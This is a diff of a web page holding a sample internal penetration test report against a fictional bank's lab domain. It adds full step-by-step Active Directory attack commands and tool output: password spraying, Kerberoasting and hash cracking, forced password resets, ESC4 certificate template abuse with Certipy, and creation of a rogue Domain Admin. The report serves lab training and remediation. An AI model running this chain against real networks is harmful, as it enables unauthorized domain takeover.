@@ -6,7 +6,7 @@
     <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' https://challenges.cloudflare.com; style-src 'self' https://cdnjs.cloudflare.com; font-src 'self' https://cdnjs.cloudflare.com; img-src 'self' data:; connect-src 'self' https://formspree.io https://hacker-news.firebaseio.com; frame-src https://challenges.cloudflare.com; form-action 'self' https://formspree.io; base-uri 'self'; object-src 'none'; upgrade-insecure-requests">
     <meta name="referrer" content="strict-origin-when-cross-origin">
     <title>Sample Report: Northwind Bank | White Rabbit Security</title>
-    <meta name="description" content="Anonymized sample internal penetration test report for a fictional client (Northwind Bank).">
+    <meta name="description" content="Sample internal penetration test report for a fictional client (Northwind Bank).">
     <meta name="theme-color" content="#060b13">
     <link rel="canonical" href="https://whiterabbitsecurity.app/example-reports/northwind-bank/">
     <link rel="icon" href="/img/favicon-32.png" type="image/png" sizes="32x32">
@@ -15,14 +15,14 @@
     <meta property="og:site_name" content="White Rabbit Security">
     <meta property="og:locale" content="en_US">
     <meta property="og:title" content="Sample Report: Northwind Bank | White Rabbit Security">
-    <meta property="og:description" content="Anonymized sample internal penetration test report for a fictional client (Northwind Bank).">
+    <meta property="og:description" content="Sample internal penetration test report for a fictional client (Northwind Bank).">
     <meta property="og:type" content="article">
     <meta property="og:url" content="https://whiterabbitsecurity.app/example-reports/northwind-bank/">
     <meta property="og:image" content="https://whiterabbitsecurity.app/wrs.jpg">
     <meta property="og:image:alt" content="White Rabbit Security crest">
     <meta name="twitter:card" content="summary">
     <meta name="twitter:title" content="Sample Report: Northwind Bank | White Rabbit Security">
-    <meta name="twitter:description" content="Anonymized sample internal penetration test report for a fictional client (Northwind Bank).">
+    <meta name="twitter:description" content="Sample internal penetration test report for a fictional client (Northwind Bank).">
     <meta name="twitter:image" content="https://whiterabbitsecurity.app/wrs.jpg">
     <link rel="stylesheet" href="/css/style.css">
     <link rel="stylesheet" href="/css/reports.css">
@@ -51,23 +51,23 @@
         </header>
 
         <section class="services report-body">
-            <div class="report-disclaimer" role="note"><p><strong>Sample report &mdash; anonymized demonstration data.</strong> This report was produced against an authorized training lab, not a client engagement. The organization name is fictional, and all IP addresses, hostnames, domain names, usernames, passwords, hashes, and lab flags have been removed. Structure, methodology, finding titles, CVSS ratings, impact, and remediation are preserved to show what a WRS report contains.</p></div>
+            <div class="report-disclaimer" role="note"><p><strong>Sample report &mdash; lab demonstration data.</strong> This report was produced against an authorized training lab, not a client engagement. The client name is fictional; the domain, hosts, accounts, passwords, hashes, and lab flags below are the fictional lab values from my test notes. Structure, methodology, finding titles, CVSS ratings, impact, and remediation are preserved to show what a WRS report contains.</p></div>
 
             <div class="service-card prose-card">
                 <h2 class="report-h2">Engagement <span class="highlight">Overview</span></h2>
                 <dl class="report-meta">
                     <dt>Client</dt><dd>Northwind Bank (fictional)</dd>
                     <dt>Assessment type</dt><dd>Internal Network Penetration Test</dd>
-                    <dt>Scope</dt><dd>One banking Active Directory domain, its Domain Controller, and an internal Certificate Authority (identifiers withheld).</dd>
+                    <dt>Scope</dt><dd>404finance.local: DC-404 (10.1.191.254, later reached at 10.1.116.49), Windows Server 2019, and the certificate authority 404finance-DC-404-CA</dd>
                     <dt>Starting position</dt><dd>Internal network access over VPN, no credentials</dd>
-                    <dt>Outcome</dt><dd>Demonstrated path to domain compromise via AD CS (ESC4)</dd>
-                    <dt>Prepared by</dt><dd>White Rabbit Security</dd>
+                    <dt>Outcome</dt><dd>Domain Admin through AD CS (ESC4), root flag recovered</dd>
+                    <dt>Prepared by</dt><dd>N3o-Qwerty, White Rabbit Security</dd>
                 </dl>
             </div>
 
             <div class="service-card prose-card">
                 <h2 class="report-h2">Executive <span class="highlight">Summary</span></h2>
-                <p>White Rabbit Security performed an internal penetration test of Northwind Bank&rsquo;s Active Directory environment starting from network-level access. A credential hardcoded in a distributed client application provided the first foothold. Password spraying and a dense chain of excessive ACLs led to control of an account with write access to an Active Directory Certificate Services template (ESC4). <strong>Rewriting that template constitutes a demonstrated path to full domain compromise.</strong></p>
+                <p>I performed an internal penetration test of Northwind Bank&rsquo;s 404finance.local domain, starting from VPN access with no credentials. The client application <code>CorpBankDialer.exe</code> contained an encoded debug password, which decoded to <code>Password123!!</code>. A password spray with that password compromised <code>karl.hackermann</code>. From there I followed a chain of GenericWrite and ForceChangePassword rights through <code>tom.reboot</code> and <code>robert.graef</code>, re-enabled the disabled service account <code>svc.services</code>, and reached <code>daniel.hoffmann</code>, who had WinRM access and the user flag. <code>svc.services</code> could write to the certificate template <code>Vuln-ESC4</code>. After rewriting the template, I requested a certificate for Administrator, authenticated as Administrator, and added a new account to Domain Admins. The test ended with Domain Admin and the root flag.</p>
                 <div class="sev-summary">
                     <div class="sev-tile sev-critical"><span class="sev-count">1</span><span class="sev-label">Critical</span></div>
                     <div class="sev-tile sev-high"><span class="sev-count">3</span><span class="sev-label">High</span></div>
@@ -75,23 +75,23 @@
                     <div class="sev-tile sev-low"><span class="sev-count">0</span><span class="sev-label">Low</span></div>
                 </div>
                 <h3 class="report-h3">Strengths</h3>
-                <p>SMB signing was enforced on the Domain Controller, and some service accounts had been disabled, showing awareness of account hygiene.</p>
+                <p>SMB signing was enforced on the Domain Controller, and some service accounts had been disabled, which showed some attention to account hygiene.</p>
                 <h3 class="report-h3">Weaknesses</h3>
-                <p>A hardcoded credential in a client binary, weak and reused passwords, a dense chain of excessive ACLs, and a certificate template writable by non-PKI administrators combined into a path to domain compromise.</p>
+                <p>A hardcoded credential in a client binary, weak and reused passwords, a dense chain of excessive ACLs, a disabled service account that a controlled account could re-enable, and a certificate template writable by a non-PKI administrator combined into full domain compromise.</p>
             </div>
 
             <div class="service-card prose-card">
                 <h2 class="report-h2">Findings <span class="highlight">Overview</span></h2>
                 <div class="table-wrap">
                 <table class="findings-table">
-                    <thead><tr><th scope="col">ID</th><th scope="col">Finding</th><th scope="col">Severity</th><th scope="col">CVSS v3.1</th></tr></thead>
+                    <thead><tr><th scope="col">ID</th><th scope="col">Finding</th><th scope="col">Severity</th><th scope="col">CVSS v3.1</th><th scope="col">Affected asset</th></tr></thead>
                     <tbody>
-                        <tr><td>N-01</td><td><a href="#n-01">AD CS Misconfigured Certificate Template (ESC4) — Demonstrated Path to Domain Compromise</a></td><td><span class="sev-badge sev-critical">Critical</span></td><td>9.9</td></tr>
-                        <tr><td>N-02</td><td><a href="#n-02">Excessive ACL Chain (GenericWrite / ForceChangePassword) Enables Lateral Movement</a></td><td><span class="sev-badge sev-high">High</span></td><td>8.8</td></tr>
-                        <tr><td>N-03</td><td><a href="#n-03">Weak Passwords and Successful Password Spraying</a></td><td><span class="sev-badge sev-high">High</span></td><td>8.1</td></tr>
-                        <tr><td>N-04</td><td><a href="#n-04">Hardcoded Credential Embedded in Distributed Client Binary</a></td><td><span class="sev-badge sev-high">High</span></td><td>7.5</td></tr>
-                        <tr><td>N-05</td><td><a href="#n-05">Controlled ACL Permits Re-Enabling a Disabled Service Account</a></td><td><span class="sev-badge sev-medium">Medium</span></td><td>6.5</td></tr>
-                        <tr><td>N-06</td><td><a href="#n-06">Interactive Access and Sensitive Data Reachable (Proof of Compromise)</a></td><td><span class="sev-badge sev-medium">Medium</span></td><td>6.5</td></tr>
+                        <tr><td>N-01</td><td><a href="#n-01">AD CS Misconfigured Certificate Template (ESC4) — Demonstrated Path to Domain Compromise</a></td><td><span class="sev-badge sev-critical">Critical</span></td><td>9.9</td><td>DC-404.404finance.local (10.1.116.49), CA 404finance-DC-404-CA, template Vuln-ESC4</td></tr>
+                        <tr><td>N-02</td><td><a href="#n-02">Excessive ACL Chain (GenericWrite / ForceChangePassword) Enables Lateral Movement</a></td><td><span class="sev-badge sev-high">High</span></td><td>8.8</td><td>404finance.local domain</td></tr>
+                        <tr><td>N-03</td><td><a href="#n-03">Weak Passwords and Successful Password Spraying</a></td><td><span class="sev-badge sev-high">High</span></td><td>8.1</td><td>404finance.local domain</td></tr>
+                        <tr><td>N-04</td><td><a href="#n-04">Hardcoded Credential Embedded in Distributed Client Binary</a></td><td><span class="sev-badge sev-high">High</span></td><td>7.5</td><td>CorpBankDialer.exe</td></tr>
+                        <tr><td>N-05</td><td><a href="#n-05">Controlled ACL Permits Re-Enabling a Disabled Service Account</a></td><td><span class="sev-badge sev-medium">Medium</span></td><td>6.5</td><td>404finance.local, account svc.services</td></tr>
+                        <tr><td>N-06</td><td><a href="#n-06">Interactive Access and Sensitive Data Reachable (Proof of Compromise)</a></td><td><span class="sev-badge sev-medium">Medium</span></td><td>6.5</td><td>DC-404, daniel.hoffmann over Evil-WinRM</td></tr>
                     </tbody>
                 </table>
                 </div>
@@ -101,24 +101,47 @@
             <div class="service-card prose-card">
                 <h2 class="report-h2">Methodology</h2>
                 <ol class="report-steps">
-                    <li><strong>Reconnaissance &amp; enumeration.</strong> Service discovery against in-scope hosts, then directory enumeration over whichever management protocols were reachable.</li>
-                    <li><strong>Attack-path analysis.</strong> Directory objects, group memberships, and access-control entries were graphed to find privilege paths from the starting account.</li>
-                    <li><strong>Exploitation.</strong> Each candidate path was validated manually and only to the extent needed to prove impact.</li>
-                    <li><strong>Impact validation.</strong> The highest privilege reached was confirmed and documented with evidence; no production data was altered beyond what proof required.</li>
-                    <li><strong>Reporting.</strong> Findings were rated with CVSS v3.1 and paired with prioritized, actionable remediation.</li>
+                    <li><strong>Reconnaissance and service discovery.</strong> I scanned the Domain Controller, checked SMB, and reviewed the web page on port 80, which listed staff names and offered a client executable.</li>
+                    <li><strong>Privilege-path analysis.</strong> I collected directory objects, group memberships, and access-control entries with the accounts I recovered, and graphed them in BloodHound.</li>
+                    <li><strong>Path validation.</strong> I tested each candidate path by hand, only as far as needed to prove impact.</li>
+                    <li><strong>Impact validation.</strong> I confirmed the highest privilege reached and recorded the evidence. No data was changed beyond what the proof required.</li>
+                    <li><strong>Reporting.</strong> I rated each finding with CVSS v3.1 and paired it with remediation steps in priority order.</li>
                 </ol>
             </div>
 
             <div class="service-card prose-card">
-                <h2 class="report-h2">Attack <span class="highlight">Narrative</span></h2>
+                <h2 class="report-h2">Attack <span class="highlight">Path</span></h2>
                 <ol class="report-steps">
-                    <li>A client application distributed to staff contained an embedded credential, recovered through basic static analysis.</li>
-                    <li>Using that foothold, a password spray against domain accounts found several users with weak passwords.</li>
-                    <li>Graph analysis exposed a chain of GenericWrite and ForceChangePassword rights between ordinary accounts, which was followed to move laterally.</li>
-                    <li>One step in the chain was a disabled service account. Write access to its account-control attribute allowed it to be re-enabled and used.</li>
-                    <li>A compromised account had interactive remote access, and sensitive data on the host was reachable (proof of compromise collected and redacted).</li>
-                    <li>The final account held write permissions over a certificate template. The template was modified to allow enrollee-supplied subject names (ESC4), which enables requesting a certificate for any account, including Domain Admins.</li>
+                    <li><strong>Hardcoded password in CorpBankDialer.exe (N-04).</strong> <code>strings</code> showed <code>DEBUG: ZGQyZWYzNDUzMGRlN2U1YmVmMjJhMDVlN2U1ZGQxNzg=</code>. Base64 decoding gave the MD5 hash <code>dd2ef34530de7e5bef22a05e7e5dd178</code>, which cracked to <code>Password123!!</code>.</li>
+                    <li><strong>Password spray (N-03).</strong> I built a username list with username-anarchy, confirmed <code>robert.graef</code> and <code>karl.hackermann</code> with kerbrute, and sprayed <code>Password123!!</code>. Only <code>karl.hackermann</code> matched.</li>
+                    <li><strong>karl.hackermann to tom.reboot (N-02).</strong> BloodHound showed <code>karl.hackermann</code> had GenericWrite over <code>tom.reboot</code>. Targeted Kerberoasting returned a ticket for <code>tom.reboot</code>, which cracked to <code>P@ssw0rd123</code>.</li>
+                    <li><strong>tom.reboot to robert.graef (N-02).</strong> <code>tom.reboot</code> had ForceChangePassword over <code>robert.graef</code>. I reset it to <code>Hacksmarter123</code>.</li>
+                    <li><strong>robert.graef resets three accounts (N-02).</strong> I reset <code>melanie.kunz</code>, <code>jan.tresor</code>, and <code>nina.inkasso</code> to <code>WEAK123.</code> and confirmed each login.</li>
+                    <li><strong>Re-enable svc.services (N-05).</strong> As <code>robert.graef</code>, I cleared the ACCOUNTDISABLE flag on <code>svc.services</code>. Its password was <code>S3rv1cePower2024!</code>.</li>
+                    <li><strong>daniel.hoffmann and the user flag (N-06).</strong> With <code>daniel.hoffmann:RemoteAccess!2024</code> I logged in over Evil-WinRM and read <code>FLAG{SafeDeposit_Unlock_404Finance_Trust2025}</code> from the desktop.</li>
+                    <li><strong>webadmin.</strong> <code>daniel.hoffmann</code> could reset <code>webadmin</code>, and I added <code>webadmin</code> to Remote Desktop Users. WinRM logins as <code>webadmin</code> were refused.</li>
+                    <li><strong>ESC4 template (N-01).</strong> Certipy, run as <code>svc.services</code> against 10.1.116.49, showed that <code>svc.services</code> could write to the template <code>Vuln-ESC4</code>. I rewrote the template with Certipy.</li>
+                    <li><strong>Domain Admin (N-01).</strong> I requested a certificate from <code>Vuln-ESC4</code> for <code>administrator@404finance.local</code>, authenticated with it over LDAPS, created the user <code>hacker</code>, and added <code>hacker</code> to Domain Admins. As <code>hacker</code> I read the root flag <code>FLAG[404Finance_ROOT_Domination]</code> from the Administrator desktop.</li>
                 </ol>
+                <h4>Key commands</h4>
+                <pre class="code-block"><code>strings CorpBankDialer.exe
+kerbrute userenum -d 404finance.local --dc DC-404 usernames.txt
+nxc smb 10.1.191.254 -u usernames.txt -p 'Password123!!' --no-bruteforce --continue-on-success
+targetedKerberoast.py -v -d '404finance.local' -u 'karl.hackermann' -p 'Password123!!'
+hashcat -m13100 -a0 tomboot_hash.txt /usr/share/wordlists/rockyou.txt
+net rpc password "robert.graef" "Hacksmarter123" -U "404finance.local"/"tom.reboot"%"P@ssw0rd123" \ 
+    -S "DC-404"
+bloodyad --host DC-404.404finance.local -d '404finance.local' -u 'ROBERT.GRAEF' -p \ 
+    'Hacksmarter123' remove uac 'svc.services' -f ACCOUNTDISABLE
+evil-winrm -i 10.1.191.254 -u 'daniel.hoffmann' -p 'RemoteAccess!2024'
+certipy-ad find -u 'svc.services@404finance.local' -p 'S3rv1cePower2024!' -dc-ip '10.1.116.49' \ 
+    -vulnerable -enabled -hide-admins
+certipy-ad template -u 'svc.services@404finance.local' -p 'S3rv1cePower2024!' -dc-ip \ 
+    '10.1.116.49' -template 'Vuln-ESC4' -write-default-configuration
+certipy-ad req -u 'svc.services@404finance.local' -p 'S3rv1cePower2024!' -dc-ip '10.1.116.49' \ 
+    -target 'DC-404.404finance.local' -ca '404finance-DC-404-CA' -template 'Vuln-ESC4' -upn \ 
+    'administrator@404finance.local' -sid 'S-1-5-21-2956725473-317782918-2795636496-500'
+certipy-ad auth -pfx administrator.pfx -dc-ip 10.1.116.49 -ldap-shell</code></pre>
             </div>
 
             <h2 class="section-title">Detailed <span class="highlight">Findings</span></h2>
@@ -128,90 +151,219 @@
                     <span class="sev-badge sev-critical">Critical</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 9.9 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> DC-404.404finance.local (10.1.116.49), CA 404finance-DC-404-CA, certificate template &quot;Vuln-ESC4&quot;</p>
                 <h4>Description</h4>
-                <p>A non-administrative account held write permissions over an AD CS certificate template. The template was reconfigured to allow enrollee-supplied subject alternative names and client authentication, the ESC4 condition.</p>
+                <p>Certipy, run as <code>svc.services</code>, found 35 templates and one certificate authority, 404finance-DC-404-CA. The template <code>Vuln-ESC4</code> was writable by <code>svc.services</code>, the ESC4 condition. I saved its current configuration and rewrote it with Certipy&rsquo;s default configuration, which sets client authentication and leaves the enrollment flags at 0. I then requested a certificate from that template with the UPN and SID of Administrator, and the CA issued it. Authenticating with the certificate gave me an LDAP session as Administrator.</p>
                 <h4>Impact</h4>
-                <p>Any account, including Domain Admins, could be impersonated by requesting a certificate in its name, a demonstrated path to full domain compromise.</p>
+                <p>Full domain compromise. As Administrator I created the user <code>hacker</code>, added it to Domain Admins, and read the root flag from the Administrator desktop.</p>
                 <h4>Remediation</h4>
                 <p>Remove write/GenericAll permissions over certificate templates from non-PKI-admin principals; restrict template enrollment and disable enrollee-supplied SAN; enable CA auditing and the strong certificate mapping enforcement (KB5014754). Review all templates with Certipy and remediate ESC1-ESC8 findings. Revert any unauthorized template changes made during testing and treat the domain as at risk of compromise until the ESC4 write path is closed.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>certipy-ad find -u 'svc.services@404finance.local' -p 'S3rv1cePower2024!' -dc-ip '10.1.116.49' \ 
+    -vulnerable -enabled -hide-admins -debug
+[*] Found 35 certificate templates
+[*] Found 1 certificate authority
+[*] Successfully retrieved CA configuration for '404finance-DC-404-CA'
+
+certipy-ad template -u 'svc.services@404finance.local' -p 'S3rv1cePower2024!' -dc-ip \ 
+    '10.1.116.49' -template 'Vuln-ESC4' -write-default-configuration
+[*] Saving current configuration to 'Vuln-ESC4.json'
+[*] Updating certificate template 'Vuln-ESC4'
+[*]     pKIExtendedKeyUsage: ['1.3.6.1.5.5.7.3.2']
+[*]     msPKI-Enrollment-Flag: 0
+Are you sure you want to apply these changes to 'Vuln-ESC4'? (y/N): y
+[*] Successfully updated 'Vuln-ESC4'
+
+certipy-ad req -u 'svc.services@404finance.local' -p 'S3rv1cePower2024!' -dc-ip '10.1.116.49' \ 
+    -target 'DC-404.404finance.local' -ca '404finance-DC-404-CA' -template 'Vuln-ESC4' -upn \ 
+    'administrator@404finance.local' -sid 'S-1-5-21-2956725473-317782918-2795636496-500'
+[*] Requesting certificate via RPC
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'administrator@404finance.local'
+[*] Certificate object SID is 'S-1-5-21-2956725473-317782918-2795636496-500'
+
+certipy-ad auth -pfx administrator.pfx -dc-ip 10.1.116.49 -ldap-shell
+[*] Authenticated to '10.1.116.49' as: 'u:FINANCE404\Administrator'
+# add_user hacker
+Adding new user with username: hacker and password: ss/=qB"=.'f+{E2 result: OK
+# add_user_to_group hacker "Domain Admins"
+Adding user: hacker to group Domain Admins result: OK
+
+evil-winrm -i '10.1.116.49' -u 'hacker' -p 'ss/=qB"=.'\''f+{E2'
+*Evil-WinRM* PS C:\Users\Administrator\Desktop&gt; type root.txt
+FLAG[404Finance_ROOT_Domination]</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://posts.specterops.io/certified-pre-owned-d95910965cd2">SpecterOps: Certified Pre-Owned</a></li>
+                    <li><a href="https://attack.mitre.org/techniques/T1649/">MITRE ATT&amp;CK T1649</a></li>
+                    <li><a href="https://support.microsoft.com/kb/5014754">Microsoft KB5014754</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="n-02">
                 <div class="finding-head">
                     <h3>N-02: Excessive ACL Chain (GenericWrite / ForceChangePassword) Enables Lateral Movement</h3>
                     <span class="sev-badge sev-high">High</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 8.8 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> 404finance.local domain</p>
                 <h4>Description</h4>
-                <p>Ordinary accounts held GenericWrite and ForceChangePassword rights over other accounts, forming a multi-hop chain.</p>
+                <p>BloodHound showed a chain of control rights between ordinary accounts: <code>karl.hackermann</code> had GenericWrite over <code>tom.reboot</code>, <code>tom.reboot</code> had ForceChangePassword over <code>robert.graef</code>, and <code>robert.graef</code> had ForceChangePassword over <code>jan.tresor</code>, <code>nina.inkasso</code>, and <code>melanie.kunz</code>. Later, <code>daniel.hoffmann</code> could reset <code>webadmin</code>. I used GenericWrite for targeted Kerberoasting of <code>tom.reboot</code>, then reset passwords along the chain.</p>
                 <h4>Impact</h4>
-                <p>Lateral movement across accounts without exploiting any software vulnerability.</p>
+                <p>Lateral movement from account to account without relying on any software vulnerability.</p>
                 <h4>Remediation</h4>
                 <p>Audit and remove non-default ForceChangePassword/GenericWrite/GenericAll rights between ordinary accounts; implement tiered administration; monitor for password-reset events and anomalous SPN additions.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>targetedKerberoast.py -v -d '404finance.local' -u 'karl.hackermann' -p 'Password123!!'
+[VERBOSE] SPN added successfully for (tom.reboot)
+[+] Printing hash for (tom.reboot)
+$krb5tgs$23$*tom.reboot$404FINANCE.LOCAL$404finance.local/tom.reboot*$27b82977b9cf6a7ced74840341be4bc0$...
+
+hashcat -m13100 -a0 tomboot_hash.txt /usr/share/wordlists/rockyou.txt
+Status...........: Cracked
+# -&gt; P@ssw0rd123
+
+nxc smb 10.1.191.254 -u 'tom.reboot' -p 'P@ssw0rd123' --shares
+[+] 404finance.local\tom.reboot:P@ssw0rd123
+
+net rpc password "robert.graef" "Hacksmarter123" -U "404finance.local"/"tom.reboot"%"P@ssw0rd123" \ 
+    -S "DC-404"
+nxc smb 10.1.191.254 -u 'robert.graef' -p 'Hacksmarter123' --shares
+[+] 404finance.local\robert.graef:Hacksmarter123
+
+bloodyAD --host DC-404.404finance.local -d '404finance.local' -u 'ROBERT.GRAEF' -p \ 
+    'Hacksmarter123' set password 'MELANIE.KUNZ' 'WEAK123.'
+bloodyAD --host DC-404.404finance.local -d '404finance.local' -u 'ROBERT.GRAEF' -p \ 
+    'Hacksmarter123' set password 'JAN.TRESOR' 'WEAK123.'
+bloodyAD --host DC-404.404finance.local -d '404finance.local' -u 'ROBERT.GRAEF' -p \ 
+    'Hacksmarter123' set password 'NINA.INKASSO' 'WEAK123.'
+[+] Password changed successfully!
+[+] Password changed successfully!
+[+] Password changed successfully!
+
+bloodyAD --host DC-404.404finance.local -d '404finance.local' -u 'daniel.hoffmann' -p \ 
+    'RemoteAccess!2024' set password 'webadmin' 'WEAK123.'
+[+] Password changed successfully!</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://bloodhound.specterops.io/resources/edges/force-change-password">BloodHound: ForceChangePassword</a></li>
+                    <li><a href="https://bloodhound.specterops.io/resources/edges/generic-write">BloodHound: GenericWrite</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="n-03">
                 <div class="finding-head">
                     <h3>N-03: Weak Passwords and Successful Password Spraying</h3>
                     <span class="sev-badge sev-high">High</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 8.1 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> 404finance.local domain</p>
                 <h4>Description</h4>
-                <p>A password spray using a short list of common passwords succeeded against multiple domain accounts.</p>
+                <p>I sprayed the password <code>Password123!!</code>, recovered from the client binary (N-04), across the username list and compromised <code>karl.hackermann</code>. Other passwords recovered later were also weak or predictable: <code>tom.reboot</code> used <code>P@ssw0rd123</code>, and the reset password <code>WEAK123.</code> worked for <code>jan.tresor</code>, <code>nina.inkasso</code>, and <code>melanie.kunz</code>.</p>
                 <h4>Impact</h4>
-                <p>Several additional footholds, used to extend the attack chain.</p>
+                <p>The spray gave me the first domain foothold, and weak passwords made the later moves between accounts easy.</p>
                 <h4>Remediation</h4>
                 <p>Enforce a strong password policy with breached-password filtering and lockout thresholds, eliminate predictable reset passwords, and move service accounts to gMSA. Reset all affected accounts.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>username-anarchy -i users.txt &gt; usernames.txt
+kerbrute userenum -d 404finance.local --dc DC-404 usernames.txt
+[+] VALID USERNAME:       robert.graef@404finance.local
+[+] VALID USERNAME:       karl.hackermann@404finance.local
+Done! Tested 43 usernames (2 valid) in 0.274 seconds
+
+nxc smb 10.1.191.254 -u usernames.txt -p 'Password123!!' --no-bruteforce --continue-on-success
+[-] 404finance.local\robert.graef:Password123!! STATUS_LOGON_FAILURE
+[+] 404finance.local\karl.hackermann:Password123!!
+[-] 404finance.local\k.hackermann:Password123!! STATUS_LOGON_FAILURE</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://attack.mitre.org/techniques/T1110/003/">MITRE ATT&amp;CK T1110.003</a></li>
+                    <li><a href="https://pages.nist.gov/800-63-3/sp800-63b.html">NIST SP 800-63B</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="n-04">
                 <div class="finding-head">
                     <h3>N-04: Hardcoded Credential Embedded in Distributed Client Binary</h3>
                     <span class="sev-badge sev-high">High</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 7.5 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> CorpBankDialer.exe (CorpBank SecureAccess v3.7.2)</p>
                 <h4>Description</h4>
-                <p>A credential was embedded in a client binary distributed to staff and could be recovered with basic static analysis.</p>
+                <p><code>CorpBankDialer.exe</code> was available from the environment. Running <code>strings</code> on it showed a debug line with a Base64 value. Decoding the Base64 gave an MD5 hash, and cracking the hash gave <code>Password123!!</code>, the password I later sprayed.</p>
                 <h4>Impact</h4>
-                <p>Anyone with a copy of the application obtains valid domain credentials.</p>
+                <p>Anyone with a copy of the application can recover the password.</p>
                 <h4>Remediation</h4>
                 <p>Never embed credentials or secrets in shipped binaries. Remove the hardcoded value, rotate it, and load secrets at runtime from a protected secret store. Add secret-scanning to the build pipeline.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>strings CorpBankDialer.exe
+Welcome to CorpBank SecureAccess v3.7.2
+DEBUG: ZGQyZWYzNDUzMGRlN2U1YmVmMjJhMDVlN2U1ZGQxNzg=
+
+# Base64-decoded value
+dd2ef34530de7e5bef22a05e7e5dd178
+
+# cracked
+dd2ef34530de7e5bef22a05e7e5dd178:Password123!!</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://cwe.mitre.org/data/definitions/798.html">CWE-798: Use of Hard-coded Credentials</a></li>
+                    <li><a href="https://attack.mitre.org/techniques/T1552/001/">MITRE ATT&amp;CK T1552.001</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="n-05">
                 <div class="finding-head">
                     <h3>N-05: Controlled ACL Permits Re-Enabling a Disabled Service Account</h3>
                     <span class="sev-badge sev-medium">Medium</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 6.5 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> 404finance.local, account svc.services</p>
                 <h4>Description</h4>
-                <p>A compromised account could modify the userAccountControl attribute of a disabled service account, allowing it to be re-enabled.</p>
+                <p>The service account <code>svc.services</code> was disabled. As <code>robert.graef</code>, I cleared its ACCOUNTDISABLE flag with bloodyAD, which brought the account back into use. <code>svc.services</code> was the account that could write to the <code>Vuln-ESC4</code> template (N-01).</p>
                 <h4>Impact</h4>
-                <p>Dormant accounts with standing privileges were brought back into use by the attacker.</p>
+                <p>A dormant account with standing rights was brought back into use during the test, and it led directly to the certificate template finding.</p>
                 <h4>Remediation</h4>
                 <p>Restrict write access to userAccountControl on service accounts, alert on ACCOUNTDISABLE changes and re-enablement of dormant accounts, and remove unused service accounts entirely rather than leaving them disabled with standing privileges.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>bloodyad --host DC-404.404finance.local -d '404finance.local' -u 'ROBERT.GRAEF' -p \ 
+    'Hacksmarter123' remove uac 'svc.services' -f ACCOUNTDISABLE
+[+] ['ACCOUNTDISABLE'] property flags removed from svc.services's userAccountControl</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://attack.mitre.org/techniques/T1098/">MITRE ATT&amp;CK T1098</a></li>
+                    <li><a href="https://learn.microsoft.com/en-us/troubleshoot/windows-server/active-directory/useraccountcontrol-manipulate-account-properties">Microsoft: userAccountControl properties</a></li>
+                </ul>
             </article>
+
             <article class="service-card prose-card finding" id="n-06">
                 <div class="finding-head">
                     <h3>N-06: Interactive Access and Sensitive Data Reachable (Proof of Compromise)</h3>
                     <span class="sev-badge sev-medium">Medium</span>
                 </div>
                 <p class="finding-cvss"><strong>CVSS v3.1:</strong> 6.5 &middot; <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N</code></p>
-                <p class="finding-asset"><strong>Affected asset:</strong> [redacted]</p>
+                <p class="finding-asset"><strong>Affected asset:</strong> DC-404 (10.1.191.254), daniel.hoffmann over Evil-WinRM</p>
                 <h4>Description</h4>
-                <p>A compromised account had interactive remote-management access to a server where sensitive files were readable.</p>
